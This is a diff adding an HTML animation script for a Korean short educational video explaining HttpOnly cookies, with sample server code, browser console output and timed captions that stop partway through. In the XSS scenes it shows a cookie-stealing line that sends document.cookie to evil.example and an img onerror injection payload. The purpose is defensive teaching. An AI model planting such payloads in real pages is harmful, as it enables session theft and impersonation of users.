@@ -1,0 +1,337 @@
+<!doctype html>
+<html lang="ko" data-resolution="portrait">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=1080, height=1920" />
+<script src="https://cdn.jsdelivr.net/npm/gsap@3.14.2/dist/gsap.min.js"></script>
+<style>
+:root {
+  --ground: #0b1220; --panel: #131c2e; --ink: #f4f6fb; --mute: #9aa6bd;
+  --blue: #3fa7d6; --orange: #f29111; --red: #ff5d5d; --green: #7ee08a; --violet: #c3a6ff;
+  --font: "Pretendard", sans-serif;
+  --mono: "Menlo", "SF Mono", monospace;
+}
+@font-face { font-family: "Pretendard"; src: url("assets/fonts/PretendardVariable.woff2") format("woff2"); font-weight: 45 920; }
+* { margin: 0; padding: 0; box-sizing: border-box; }
+html, body { width: 1080px; height: 1920px; overflow: hidden; background: var(--ground); }
+#root { position: relative; width: 100%; height: 100%; font-variant-ligatures: none; font-family: var(--font); color: var(--ink); overflow: hidden;
+  background: radial-gradient(1200px 900px at 80% -10%, #16365a 0%, transparent 60%),
+              radial-gradient(900px 900px at -10% 110%, #3a2410 0%, transparent 55%), var(--ground); }
+.clip { position: absolute; inset: 0; }
+.brand { position: absolute; top: 110px; left: 70px; right: 70px; display: flex; justify-content: space-between; align-items: center;
+  font-size: 34px; font-weight: 700; color: var(--mute); letter-spacing: 0.02em; }
+.brand b { color: var(--blue); } .brand b em { color: var(--orange); font-style: normal; }
+.prog { display: flex; gap: 12px; }
+.prog i { display: block; width: 56px; height: 12px; border-radius: 6px; background: #26324a; }
+.scene { padding: 210px 70px 0; display: flex; flex-direction: column; gap: 26px; }
+.pill { align-self: flex-start; padding: 12px 26px; border-radius: 999px; background: #1d2a44; color: var(--blue);
+  font-size: 34px; font-weight: 700; }
+.hook { display: flex; flex-direction: column; gap: 50px; padding-top: 140px; }
+.big { font-size: 150px; line-height: 1.12; font-weight: 800; letter-spacing: -0.04em; }
+.big em { font-style: normal; color: var(--orange); }
+.sub { font-size: 64px; font-weight: 700; color: var(--mute); } .sub b { color: var(--ink); }
+.title { font-size: 80px; font-weight: 800; letter-spacing: -0.03em; line-height: 1.1; }
+.desc { font-size: 46px; color: var(--mute); font-weight: 600; margin-top: -8px; } .desc b { color: var(--orange); }
+.code { background: #0a0f1a; border: 2px solid #26324a; border-radius: 26px; padding: 30px 32px; font-family: var(--mono);
+  font-size: 42px; line-height: 1.5; color: #d9e1f2; white-space: pre; box-shadow: 0 30px 60px rgba(0,0,0,.35);
+  font-variant-ligatures: none; font-feature-settings: "liga" 0, "calt" 0; }
+.code.sm { font-size: 34px; padding: 26px 28px; }
+.code .ln { margin: 0 -14px; padding: 0 14px; border-radius: 10px; }
+.code .ln.mk { background: rgba(242,145,17,.13); }
+.kw { color: var(--blue); font-weight: 700; } .st { color: var(--green); } .nu { color: var(--orange); } .cm { color: #6f7d98; } .es { color: var(--orange); font-weight: 700; }
+.term { background: #05080f; border: 2px solid #26324a; border-radius: 22px; padding: 18px 32px 22px; font-family: var(--mono);
+  font-size: 40px; line-height: 1.4; color: var(--ink); white-space: pre; tab-size: 8; }
+.term i { display: block; font-style: normal; font-family: var(--font); font-size: 28px; font-weight: 700; color: var(--mute); margin-bottom: 6px; }
+.term .cmd { color: var(--blue); }
+.term.err { border-color: rgba(255,93,93,.5); color: var(--red); font-size: 34px; white-space: normal; }
+.warn small { font-size: 36px; color: var(--mute); font-weight: 600; }
+.nest > div, .nest > div div { border: 3px solid; border-radius: 22px; padding: 16px 26px 20px; display: flex; flex-direction: column; gap: 12px; }
+.nest b { font-size: 38px; font-weight: 800; font-family: var(--mono); }
+.nest .k1 { border-color: var(--orange); } .nest .k1 > b { color: var(--orange); }
+.nest .k2 { border-color: var(--green); } .nest .k2 > b { color: var(--green); }
+.nest .k3 { border-color: var(--violet); } .nest .k3 > b { color: var(--violet); }
+.chips { display: flex; flex-wrap: wrap; gap: 18px; }
+.chips span { padding: 16px 30px; background: var(--panel); border-radius: 18px; font-size: 42px; font-weight: 700; }
+.warn, .note { padding: 26px 36px; border-radius: 24px; font-size: 44px; font-weight: 700; line-height: 1.45; }
+.warn { background: rgba(255,93,93,.12); border-left: 10px solid var(--red); } .warn b { color: var(--red); }
+.note { background: rgba(63,167,214,.12); border-left: 10px solid var(--blue); } .note b { color: var(--orange); }
+.note small { font-size: 38px; color: var(--mute); font-weight: 600; font-family: var(--mono); }
+code { font-family: var(--mono); color: var(--orange); }
+.var { display: grid; grid-template-columns: 1fr 1.3fr 1fr; gap: 18px; }
+.var div { background: var(--panel); border-radius: 24px; padding: 20px 30px 24px; display: flex; flex-direction: column; gap: 4px; }
+.var small { font-size: 32px; font-weight: 700; color: var(--mute); }
+.var b { font-family: var(--mono); font-size: 64px; }
+.var .v { border: 4px dashed var(--orange); } .var .v b { color: var(--orange); }
+.tbl { align-self: flex-start; }
+.tlabel { font-size: 34px; font-weight: 700; color: var(--mute); margin-bottom: 10px; }
+.tbl table { border-collapse: collapse; font-family: var(--mono); font-size: 40px; background: var(--panel); border-radius: 18px; overflow: hidden; }
+.tbl th { color: var(--blue); text-align: left; padding: 12px 32px; background: #1a2640; }
+.tbl th u { text-decoration: none; color: var(--orange); }
+.tbl td { padding: 10px 32px; border-top: 1px solid #26324a; }
+.tbl tr.k1 td { color: var(--orange); } .tbl tr.k2 td { color: var(--green); } .tbl tr.k3 td { color: var(--violet); }
+.tbl tr.out td { color: #5b6782; text-decoration: line-through; }
+.tbl td.nl { color: var(--red) !important; font-style: italic; font-weight: 700; background: rgba(255,93,93,.12); }
+.link { align-self: flex-start; font-family: var(--mono); font-size: 38px; color: var(--mute); padding: 6px 0 6px 26px;
+  border-left: 8px solid var(--orange); }
+.link b { color: var(--orange); }
+.arrow { font-family: var(--mono); font-size: 38px; color: var(--orange); font-weight: 700; }
+.vs { display: grid; grid-template-columns: 1fr 1fr; gap: 22px; }
+.card { background: var(--panel); border-radius: 26px; padding: 26px 32px; display: flex; flex-direction: column; gap: 6px; }
+.card b { font-family: var(--mono); font-size: 52px; color: var(--blue); }
+.vs .card span { font-size: 44px; font-weight: 800; } .vs .card .ok { color: var(--green); } .vs .card .ng { color: var(--red); }
+.res { display: flex; flex-wrap: wrap; align-items: center; gap: 14px; margin-top: -6px; }
+.res i { font-style: normal; font-size: 34px; color: var(--mute); font-weight: 700; }
+.res span { padding: 8px 22px; border-radius: 14px; background: var(--panel); font-size: 40px; font-weight: 700; }
+.res span.k1 { color: var(--orange); } .res span.k2 { color: var(--green); } .res span.k3 { color: var(--violet); }
+.res span.bad { color: var(--red); background: rgba(255,93,93,.14); box-shadow: inset 0 0 0 3px var(--red); } .vs .card em { font-style: normal; color: var(--orange); }
+.list { display: flex; flex-direction: column; gap: 16px; }
+.row { display: flex; align-items: center; gap: 30px; background: var(--panel); border-radius: 22px; padding: 14px 36px; font-size: 48px;
+  transform-origin: left center; }
+.row .no { font-size: 52px; font-weight: 900; color: var(--orange); width: 50px; }
+.row b { font-family: var(--mono); color: var(--blue); white-space: pre-line; }
+.cta { margin-top: 20px; font-size: 54px; font-weight: 800; text-align: center; }
+.arr { display: flex; align-items: flex-start; gap: 14px; }
+.arr .nm { font-family: var(--mono); font-size: 38px; font-weight: 700; color: var(--mute); padding-top: 34px; margin-right: 6px; }
+.arr .nm.tn { margin-left: 30px; color: var(--blue); }
+.cw { display: flex; flex-direction: column; align-items: center; gap: 6px; }
+.cw small { font-family: var(--mono); font-size: 32px; font-weight: 700; color: var(--mute); height: 40px; }
+.box { position: relative; width: 150px; height: 110px; background: var(--panel); border: 3px solid #26324a; border-radius: 18px; }
+.box b { position: absolute; inset: 0; display: flex; align-items: center; justify-content: center;
+  font-family: var(--mono); font-size: 56px; font-weight: 800; }
+.box.ghost { border: 3px dashed var(--red); background: rgba(255,93,93,.08); } .box.ghost b { color: var(--red); }
+.k1 { color: var(--orange); } .k2 { color: var(--green); } .k3 { color: var(--violet); } .z { color: var(--mute); }
+#sc-swap .arr .cw:last-child .box { border-style: dashed; border-color: var(--blue); }
+.gridw { display: flex; flex-direction: column; gap: 22px; }
+.grid { display: grid; gap: 12px; align-items: center; }
+.grid i { font-style: normal; font-family: var(--mono); font-size: 32px; font-weight: 700; color: var(--mute); text-align: center; }
+.grid b { height: 96px; background: var(--panel); border-radius: 16px; display: flex; align-items: center; justify-content: center;
+  font-family: var(--mono); font-size: 52px; font-weight: 800; }
+.grid b.k1 { box-shadow: inset 0 0 0 4px var(--orange); }
+.dims { display: flex; flex-wrap: wrap; gap: 16px; }
+.dims span { padding: 12px 26px; background: var(--panel); border-radius: 16px; font-size: 40px; font-weight: 700; }
+.dims em { font-style: normal; color: var(--orange); }
+.share { display: flex; gap: 12px; }
+.pp { width: 140px; display: flex; flex-direction: column; align-items: center; gap: 6px; }
+.pp .cd { width: 140px; height: 190px; background: var(--panel); border: 3px solid var(--orange); border-radius: 18px;
+  display: flex; flex-direction: column; align-items: center; justify-content: center; font-size: 46px; line-height: 1.15; }
+.pp.left .cd { border: 3px dashed var(--green); background: rgba(126,224,138,.08); }
+.pp small { font-size: 30px; font-weight: 700; color: var(--mute); } .pp.left small { color: var(--green); }
+.chips .gt { background: none; padding: 16px 0; color: var(--mute); }
+.cap { top: auto; bottom: 260px; height: auto; display: flex; justify-content: center; padding: 0 60px; }
+.cap span { background: rgba(0,0,0,.78); color: #fff; font-size: 48px; font-weight: 700; line-height: 1.4; padding: 16px 30px;
+  border-radius: 18px; text-align: center; word-break: keep-all; }
+.bar { position: absolute; left: 0; bottom: 0; height: 10px; width: 1080px; background: var(--orange); transform-origin: left center; }
+
+.chips em { font-style: normal; color: var(--orange); }
+.chips .k1 { color: var(--orange); font-family: var(--mono); } .chips .k2 { color: var(--green); font-family: var(--mono); }
+.chips .r { color: var(--red); }
+.vs .card small { font-size: 32px; color: var(--mute); font-weight: 700; }
+.vs .card span { font-family: var(--mono); font-size: 44px; color: var(--blue); font-weight: 800; }
+.vs .card.on b, .vs .card.on span { color: var(--orange); }
+.flow { display: flex; flex-direction: column; gap: 14px; }
+.flow div { display: flex; align-items: center; gap: 18px; font-size: 40px; font-weight: 700; }
+.flow code { background: var(--panel); padding: 8px 20px; border-radius: 14px; }
+.flow em { font-style: normal; color: var(--mute); }
+.ig { display: grid; gap: 10px; align-items: center; }
+.ig i { font-style: normal; font-family: var(--mono); font-size: 32px; font-weight: 700; color: var(--mute); text-align: center; }
+.ig b { height: 92px; background: var(--panel); border-radius: 16px; display: flex; align-items: center; justify-content: center;
+  font-size: 44px; font-weight: 800; }
+.ig b.out { color: #5b6782; text-decoration: line-through; box-shadow: inset 0 0 0 3px var(--red); }
+.ig b.z { background: none; border: 3px dashed #26324a; }
+.k0 { color: var(--ink); }
+.tbl tr.hi td { color: var(--orange); }
+.code .ar, code.ar { color: var(--orange); font-weight: 800; }
+.code.hero { font-size: 84px; align-self: flex-start; padding: 30px 50px; }
+.res span.out { color: #5b6782; text-decoration: line-through; box-shadow: inset 0 0 0 3px var(--red); }
+.parts { display: flex; gap: 18px; align-items: flex-start; }
+.parts div { display: flex; flex-direction: column; align-items: center; gap: 10px; }
+.parts code { font-size: 44px; font-weight: 800; background: var(--panel); padding: 22px 22px; border-radius: 18px; white-space: pre; }
+.parts small { font-size: 34px; font-weight: 700; color: var(--mute); }
+.warn small, .note small { white-space: pre-wrap; }
+
+.jsfile { display: flex; flex-direction: column; gap: 0; }
+.jsfile .fn { align-self: flex-start; font-family: var(--mono); font-size: 30px; font-weight: 700; color: var(--blue);
+  background: var(--panel); padding: 6px 20px; border-radius: 14px 14px 0 0; }
+.jsfile .code { border-top-left-radius: 0; }
+
+.hook { gap: 40px; }
+.hook .desc b { color: var(--orange); }
+.hook .desc small { display: block; font-size: 34px; color: var(--mute); margin-top: 10px; }
+.hook .code .hdr { font-size: 38px; } .hook .code .hdr em { font-style: normal; color: var(--orange); font-weight: 800; }
+.src { font-size: 32px; color: var(--mute); margin: 0; line-height: 1.4; }
+.code.sm { line-height: 1.2; font-size: 29px; padding: 10px 24px; }
+.duo { display: grid; grid-template-columns: 1fr auto; gap: 22px; align-items: stretch; }
+.duo .term, .term { font-size: 36px; line-height: 1.35; padding: 18px 28px 22px; }
+.term div { white-space: pre-wrap; word-break: break-all; }
+.term .ok { color: var(--green); }
+.warn, .note { font-size: 38px; padding: 20px 30px; }
+.note i, .warn i { display: block; font-style: normal; font-size: 30px; font-weight: 800; opacity: .8; }
+.note b { color: var(--blue); } .warn b { color: var(--red); }
+.tlabel { font-size: 30px; margin: 0; }
+#sc-problem, #sc-set, #sc-sent, #sc-jsset, #sc-limit { gap: 14px; }
+.flow3 { display: grid; grid-template-columns: 1fr auto 1fr; gap: 16px; align-items: center; }
+.flow3 div { background: var(--panel); border-radius: 22px; padding: 20px 24px; font-size: 38px; font-weight: 800; }
+.flow3 div small { display: block; font-family: var(--mono); font-size: 30px; color: var(--orange); margin-top: 6px; }
+.flow3 .bad { color: var(--red); border: 4px solid var(--red); }
+.flow3 span { font-size: 56px; color: var(--red); font-weight: 800; }
+.ats { display: flex; flex-direction: column; gap: 12px; }
+.at { background: var(--panel); border-radius: 20px; padding: 16px 26px; display: grid; grid-template-columns: 330px 1fr; align-items: center; }
+.at code { font-size: 36px; color: var(--orange); font-weight: 800; }
+.at span { font-size: 34px; font-weight: 700; white-space: pre-wrap; line-height: 1.3; }
+.vs.pc .card { gap: 14px; border-top: 10px solid; }
+.vs.pc .card small { font-size: 40px; font-weight: 800; }
+.vs.pc .card p { margin: 0; font-size: 36px; font-weight: 700; line-height: 1.35; white-space: pre-wrap;
+  background: #0b1220; border-radius: 16px; padding: 14px 18px; }
+.vs.pc .card.ok { border-color: var(--green); } .vs.pc .card.ok small { color: var(--green); }
+.vs.pc .card.ng { border-color: var(--red); } .vs.pc .card.ng small { color: var(--red); }
+#sc-outro .row b { font-family: var(--font); font-weight: 800; white-space: pre-wrap; }
+
+</style>
+</head>
+<body>
+<div id="root" data-composition-id="main" data-start="0" data-duration="127.84" data-width="1080" data-height="1920">
+  <div class="brand"><b>HttpOnly <em>쿠키</em> 정리</b><div class="prog"><i></i><i></i><i></i><i></i><i></i></div></div>
+  <section id="sc-hook" class="clip scene" data-start="0.000" data-duration="18.716" data-track-index="1"><div class="hook"><div class="pill in">CS · 웹 보안</div><h1 class="big in">HttpOnly<br/><em>쿠키</em></h1><p class="desc in">JS로는 <b>못 읽고</b>, HTTP 요청에만 실린다<small>document.cookie 같은 HTTP 외 API에서 숨긴다</small></p><div class="code in"><span class="hdr">Set-Cookie: sid=abc123; <em>HttpOnly</em></span></div><p class="src in">IETF RFC 6265 · 처음은 2002년 무렵 IE6 SP1 (OWASP)</p></div></section>
+<section id="sc-problem" class="clip scene" data-start="18.716" data-duration="9.279" data-track-index="1"><div class="pill in">STEP 1 · 문제</div><h2 class="title in">JS가 다 읽는다</h2><p class="desc in">로그인 쿠키(<b>sid</b>)까지 <b>그대로</b> 보인다</p><div class="jsfile in"><div class="fn">server.js</div><div class="code sm"><div class="ln"><span class="kw">const</span> http = require(<span class="st">'http'</span>);</div><div class="ln"><span class="kw">const</span> fs = require(<span class="st">'fs'</span>);</div><div class="ln">http.createServer((req, res) <span class="ar">=&gt;</span> {</div><div class="ln">  <span class="kw">if</span> (req.url === <span class="st">'/me'</span>)</div><div class="ln">    <span class="kw">return</span> res.end(</div><div class="ln">      req.headers.cookie</div><div class="ln">        ?.includes(<span class="st">'sid=abc123'</span>)</div><div class="ln">        ? <span class="st">'민지님 안녕하세요'</span></div><div class="ln">        : <span class="st">'누구세요?'</span>);</div><div class="ln mk">  res.setHeader(<span class="st">'Set-Cookie'</span>, [</div><div class="ln mk">    <span class="st">'sid=abc123'</span>,</div><div class="ln mk">    <span class="st">'theme=dark'</span>]);</div><div class="ln">  res.end(fs.readFileSync(</div><div class="ln">    <span class="st">'index.html'</span>));</div><div class="ln">}).listen(<span class="nu">3000</span>);</div></div></div><div class="jsfile in"><div class="fn">index.html</div><div class="code sm"><div class="ln">&lt;!doctype html&gt;</div><div class="ln">&lt;meta charset=<span class="st">"utf-8"</span>&gt;</div><div class="ln">&lt;script type=<span class="st">"module"</span>&gt;</div><div class="ln mk">console.log(document.cookie);</div><div class="ln">&lt;/script&gt;</div></div></div><div class="duo in"><div class="term"><i>브라우저 콘솔</i><div class="ok">sid=abc123; theme=dark</div></div><div class="warn"><b>세션 ID</b>가<br/>보인다</div></div></section>
+<section id="sc-xss" class="clip scene" data-start="27.995" data-duration="13.479" data-track-index="1"><div class="pill in">STEP 1 · XSS라면</div><h2 class="title in">쿠키를 훔쳐 간다</h2><p class="desc in"><b>XSS</b>: 남이 끼워 넣은 스크립트가 내 페이지에서 실행</p><div class="tlabel in">보여 주기만 · 실행하지 않음</div><div class="code in"><div class="ln"><span class="cm">// 공격자가 끼워 넣은 스크립트</span></div><div class="ln"><span class="kw">new</span> Image().src =</div><div class="ln">  <span class="st">'https://evil.example/?c='</span></div><div class="ln mk">  + document.cookie;</div></div><div class="flow3 in"><div>내 페이지<small>document.cookie</small></div><span>→</span><div class="bad">공격자 서버<small>sid=abc123</small></div></div><div class="warn in">훔친 세션 ID로<br/><b>로그인한 척</b>할 수 있다</div></section>
+<section id="sc-set" class="clip scene" data-start="41.474" data-duration="11.007" data-track-index="1"><div class="pill in">STEP 2 · 붙이기</div><h2 class="title in">HttpOnly 한 단어</h2><p class="desc in">서버의 <b>Set-Cookie</b>에 붙인다</p><div class="tlabel in">server.js · 이 줄만 바꿈 (index.html은 앞 장면 그대로)</div><div class="jsfile in"><div class="fn">server.js</div><div class="code sm"><div class="ln mk">    <span class="st">'sid=abc123; HttpOnly'</span>,</div></div></div><div class="duo in"><div class="term"><i>브라우저 콘솔</i><div class="ok">theme=dark</div></div><div class="note"><b>sid</b>가<br/>안 보인다</div></div></section>
+<section id="sc-sent" class="clip scene" data-start="52.481" data-duration="10.215" data-track-index="1"><div class="pill in">STEP 2 · 요청엔</div><h2 class="title in">그래도 실린다</h2><p class="desc in">JS에서만 숨기고 <b>요청엔 그대로</b></p><div class="tlabel in">index.html · server.js는 HttpOnly를 붙인 그대로</div><div class="jsfile in"><div class="fn">index.html</div><div class="code sm"><div class="ln">&lt;!doctype html&gt;</div><div class="ln">&lt;meta charset=<span class="st">"utf-8"</span>&gt;</div><div class="ln">&lt;script type=<span class="st">"module"</span>&gt;</div><div class="ln">console.log(document.cookie);</div><div class="ln mk"><span class="kw">const</span> r = <span class="kw">await</span> fetch(<span class="st">'/me'</span>);</div><div class="ln mk">console.log(<span class="kw">await</span> r.text());</div><div class="ln">&lt;/script&gt;</div></div></div><div class="duo in"><div class="term"><i>브라우저 콘솔</i><div class="ok">theme=dark</div><div class="ok">민지님 안녕하세요</div></div><div class="note">서버는<br/><b>sid</b>를 받았다</div></div></section>
+<section id="sc-jsset" class="clip scene" data-start="62.696" data-duration="9.231" data-track-index="1"><div class="pill in">STEP 3 · 서버만</div><h2 class="title in">JS로는 못 만든다</h2><p class="desc in">HttpOnly 쿠키는 <b>만들 수도, 덮어쓸 수도</b> 없다</p><div class="tlabel in">index.html · server.js는 그대로</div><div class="jsfile in"><div class="fn">index.html</div><div class="code sm"><div class="ln">&lt;!doctype html&gt;</div><div class="ln">&lt;meta charset=<span class="st">"utf-8"</span>&gt;</div><div class="ln">&lt;script type=<span class="st">"module"</span>&gt;</div><div class="ln mk">document.cookie =</div><div class="ln mk">  <span class="st">'token=xyz; HttpOnly'</span>;</div><div class="ln mk">document.cookie = <span class="st">'sid=hacked'</span>;</div><div class="ln">console.log(document.cookie);</div><div class="ln"><span class="kw">const</span> r = <span class="kw">await</span> fetch(<span class="st">'/me'</span>);</div><div class="ln">console.log(<span class="kw">await</span> r.text());</div><div class="ln">&lt;/script&gt;</div></div></div><div class="duo in"><div class="term"><i>브라우저 콘솔</i><div class="ok">theme=dark</div><div class="ok">민지님 안녕하세요</div></div><div class="note">token · sid=hacked<br/><b>둘 다 무시</b></div></div></section>
+<section id="sc-limit" class="clip scene" data-start="71.927" data-duration="12.327" data-track-index="1"><div class="pill in">STEP 4 · 한계</div><h2 class="title in">XSS는 못 막는다</h2><p class="desc in">값은 못 훔쳐도 <b>사용자 대신 요청</b>은 된다</p><div class="tlabel in">index.html · server.js는 HttpOnly 그대로</div><div class="jsfile in"><div class="fn">index.html</div><div class="code sm"><div class="ln">&lt;!doctype html&gt;</div><div class="ln">&lt;meta charset=<span class="st">"utf-8"</span>&gt;</div><div class="ln">&lt;div id=<span class="st">"box"</span>&gt;&lt;/div&gt;</div><div class="ln">&lt;script type=<span class="st">"module"</span>&gt;</div><div class="ln"><span class="cm">// 끼워 넣은 댓글(XSS)</span></div><div class="ln">box.innerHTML = <span class="st">'&lt;img src=x '</span></div><div class="ln mk">  + <span class="st">'onerror="fetch(`/me`)'</span></div><div class="ln mk">  + <span class="st">'.then(r =&gt; r.text())'</span></div><div class="ln mk">  + <span class="st">'.then(console.log)"&gt;'</span>;</div><div class="ln">&lt;/script&gt;</div></div></div><div class="duo in"><div class="term"><i>브라우저 콘솔</i><div class="ok">민지님 안녕하세요</div></div><div class="warn">쿠키가<br/><b>자동으로 실림</b></div></div><div class="note in">XSS 방어(출력 이스케이프 · CSP)와 <b>함께</b> 쓴다</div></section>
+<section id="sc-combo" class="clip scene" data-start="84.254" data-duration="11.415" data-track-index="1"><div class="pill in">STEP 4 · 함께 쓰기</div><h2 class="title in">OWASP 권장 조합</h2><p class="desc in">세션 쿠키엔 <b>속성을 함께</b></p><div class="code in"><div class="ln">res.setHeader(<span class="st">'Set-Cookie'</span>,</div><div class="ln mk">  <span class="st">'__Host-sid=abc123; Path=/;'</span></div><div class="ln mk">  + <span class="st">' Secure; HttpOnly;'</span></div><div class="ln mk">  + <span class="st">' SameSite=Strict'</span>);</div></div><div class="ats in"><div class="at"><code>Secure</code><span>HTTPS 요청에만</span></div><div class="at"><code>HttpOnly</code><span>JS에서 숨김</span></div><div class="at"><code>SameSite=Strict</code><span>다른 사이트에서 시작된
+요청엔 안 실림</span></div><div class="at"><code>__Host-</code><span>Secure · Path=/ · Domain 없음
+→ 이 호스트로만</span></div></div></section>
+<section id="sc-store" class="clip scene" data-start="95.669" data-duration="13.695" data-track-index="1"><div class="pill in">STEP 5 · 저장 위치</div><h2 class="title in">localStorage vs 쿠키</h2><p class="desc in">세션 ID를 <b>웹 스토리지</b>에 두지 않는다 (OWASP)</p><div class="vs pc in"><div class="card ng"><small>localStorage</small><p>JS가 언제든
+읽는다</p><p>XSS 한 번에
+그대로 유출</p></div><div class="card ok"><small>HttpOnly 쿠키</small><p>JS가
+못 읽는다</p><p>요청에 자동으로
+실린다</p></div></div><div class="warn in">자동으로 실리니 <b>CSRF 대책</b>도 함께<i>SameSite · CSRF 토큰</i></div></section>
+<section id="sc-outro" class="clip scene" data-start="109.364" data-duration="18.476" data-track-index="1"><div class="pill in">정리</div><h2 class="title in">HttpOnly 쿠키</h2><div class="list in"><div class="row" id="ex1"><span class="no">1</span><b>HttpOnly = JS에서
+쿠키를 숨기는 속성</b></div><div class="row" id="ex2"><span class="no">2</span><b>요청엔 그대로 실리고,
+서버만 붙일 수 있다</b></div><div class="row" id="ex3"><span class="no">3</span><b>XSS 자체는 못 막는다
+→ 다른 방어와 함께</b></div><div class="row" id="ex4"><span class="no">4</span><b>Secure · SameSite와
+같이 붙인다</b></div></div><div class="cta in">👍 구독 · 좋아요</div></section>
+  <div id="cap-hook-0" class="clip cap" data-start="0.250" data-duration="2.575" data-track-index="2"><span>씨에스, 에이치티티피 온리 쿠키!</span></div>
+<div id="cap-hook-1" class="clip cap" data-start="2.825" data-duration="0.961" data-track-index="2"><span>에이치티티피 온리는</span></div>
+<div id="cap-hook-2" class="clip cap" data-start="3.785" data-duration="2.024" data-track-index="2"><span>쿠키에 붙이는 속성이에요.</span></div>
+<div id="cap-hook-3" class="clip cap" data-start="5.810" data-duration="1.931" data-track-index="2"><span>붙이면 도큐먼트 쿠키 같은 자바스크립트</span></div>
+<div id="cap-hook-4" class="clip cap" data-start="7.741" data-duration="2.192" data-track-index="2"><span>에이피아이로는 그 쿠키를 읽을 수 없고,</span></div>
+<div id="cap-hook-5" class="clip cap" data-start="9.933" data-duration="2.192" data-track-index="2"><span>에이치티티피 요청에만 실려요.</span></div>
+<div id="cap-hook-6" class="clip cap" data-start="12.125" data-duration="2.276" data-track-index="2"><span>알에프씨 6265에 정의돼 있고,</span></div>
+<div id="cap-hook-7" class="clip cap" data-start="14.401" data-duration="1.819" data-track-index="2"><span>2002년쯤 마이크로소프트가 인터넷</span></div>
+<div id="cap-hook-8" class="clip cap" data-start="16.220" data-duration="2.246" data-track-index="2"><span>익스플로러 6에 처음 넣었어요.</span></div>
+<div id="cap-problem-0" class="clip cap" data-start="18.841" data-duration="2.584" data-track-index="2"><span>보통 쿠키는 자바스크립트로 읽혀요.</span></div>
+<div id="cap-problem-1" class="clip cap" data-start="21.425" data-duration="2.173" data-track-index="2"><span>서버가 로그인 쿠키와 테마 쿠키를 주고,</span></div>
+<div id="cap-problem-2" class="clip cap" data-start="23.598" data-duration="1.912" data-track-index="2"><span>페이지에서 도큐먼트 쿠키를 찍으면,</span></div>
+<div id="cap-problem-3" class="clip cap" data-start="25.511" data-duration="2.234" data-track-index="2"><span>세션 아이디까지 그대로 보여요.</span></div>
+<div id="cap-xss-0" class="clip cap" data-start="28.120" data-duration="2.612" data-track-index="2"><span>여기에 엑스에스에스가 있으면 문제예요.</span></div>
+<div id="cap-xss-1" class="clip cap" data-start="30.732" data-duration="2.267" data-track-index="2"><span>엑스에스에스는 공격자가 끼워 넣은 스크립트가</span></div>
+<div id="cap-xss-2" class="clip cap" data-start="32.999" data-duration="2.500" data-track-index="2"><span>내 페이지에서 실행되는 공격이에요.</span></div>
+<div id="cap-xss-3" class="clip cap" data-start="35.499" data-duration="1.409" data-track-index="2"><span>그 스크립트가 도큐먼트 쿠키를</span></div>
+<div id="cap-xss-4" class="clip cap" data-start="36.907" data-duration="1.576" data-track-index="2"><span>읽어 공격자 서버로 보내면,</span></div>
+<div id="cap-xss-5" class="clip cap" data-start="38.484" data-duration="0.886" data-track-index="2"><span>세션 아이디를 훔쳐</span></div>
+<div id="cap-xss-6" class="clip cap" data-start="39.370" data-duration="1.854" data-track-index="2"><span>로그인한 척할 수 있어요.</span></div>
+<div id="cap-set-0" class="clip cap" data-start="41.599" data-duration="1.151" data-track-index="2"><span>그래서 로그인 쿠키에</span></div>
+<div id="cap-set-1" class="clip cap" data-start="42.750" data-duration="2.058" data-track-index="2"><span>에이치티티피 온리를 붙여요.</span></div>
+<div id="cap-set-2" class="clip cap" data-start="44.808" data-duration="2.257" data-track-index="2"><span>서버 코드는 한 단어만 바뀌어요.</span></div>
+<div id="cap-set-3" class="clip cap" data-start="47.065" data-duration="2.192" data-track-index="2"><span>같은 페이지에서 도큐먼트 쿠키를 찍으면,</span></div>
+<div id="cap-set-4" class="clip cap" data-start="49.258" data-duration="1.157" data-track-index="2"><span>이제 테마 쿠키만 보이고</span></div>
+<div id="cap-set-5" class="clip cap" data-start="50.414" data-duration="1.817" data-track-index="2"><span>세션 아이디는 안 보여요.</span></div>
+<div id="cap-sent-0" class="clip cap" data-start="52.606" data-duration="2.397" data-track-index="2"><span>그래도 쿠키가 없어진 건 아니에요.</span></div>
+<div id="cap-sent-1" class="clip cap" data-start="55.003" data-duration="1.325" data-track-index="2"><span>페치로 내 정보를 요청하면</span></div>
+<div id="cap-sent-2" class="clip cap" data-start="56.328" data-duration="1.390" data-track-index="2"><span>쿠키가 그대로 실려서,</span></div>
+<div id="cap-sent-3" class="clip cap" data-start="57.718" data-duration="2.528" data-track-index="2"><span>서버는 민지님 안녕하세요라고 답해요.</span></div>
+<div id="cap-sent-4" class="clip cap" data-start="60.246" data-duration="2.200" data-track-index="2"><span>자바스크립트에서만 숨긴 거예요.</span></div>
+<div id="cap-jsset-0" class="clip cap" data-start="62.821" data-duration="1.337" data-track-index="2"><span>에이치티티피 온리 쿠키는</span></div>
+<div id="cap-jsset-1" class="clip cap" data-start="64.158" data-duration="1.862" data-track-index="2"><span>서버만 만들 수 있어요.</span></div>
+<div id="cap-jsset-2" class="clip cap" data-start="66.021" data-duration="1.446" data-track-index="2"><span>도큐먼트 쿠키에 에이치티티피</span></div>
+<div id="cap-jsset-3" class="clip cap" data-start="67.467" data-duration="1.735" data-track-index="2"><span>온리를 붙여 대입하면 무시되고,</span></div>
+<div id="cap-jsset-4" class="clip cap" data-start="69.202" data-duration="2.475" data-track-index="2"><span>같은 이름으로 덮어쓰려 해도 무시돼요.</span></div>
+<div id="cap-limit-0" class="clip cap" data-start="72.052" data-duration="2.901" data-track-index="2"><span>하지만 엑스에스에스 자체를 막지는 못해요.</span></div>
+<div id="cap-limit-1" class="clip cap" data-start="74.953" data-duration="2.136" data-track-index="2"><span>끼워 넣은 스크립트가 페치로 요청을 보내면,</span></div>
+<div id="cap-limit-2" class="clip cap" data-start="77.089" data-duration="1.110" data-track-index="2"><span>쿠키가 자동으로 실려서</span></div>
+<div id="cap-limit-3" class="clip cap" data-start="78.199" data-duration="2.146" data-track-index="2"><span>민지님으로 요청이 성공해요.</span></div>
+<div id="cap-limit-4" class="clip cap" data-start="80.345" data-duration="1.334" data-track-index="2"><span>값을 훔치지 못할 뿐,</span></div>
+<div id="cap-limit-5" class="clip cap" data-start="81.679" data-duration="2.325" data-track-index="2"><span>사용자 대신 행동할 수는 있어요.</span></div>
+<div id="cap-combo-0" class="clip cap" data-start="84.379" data-duration="1.533" data-track-index="2"><span>그래서 오와스프는 세션 쿠키에</span></div>
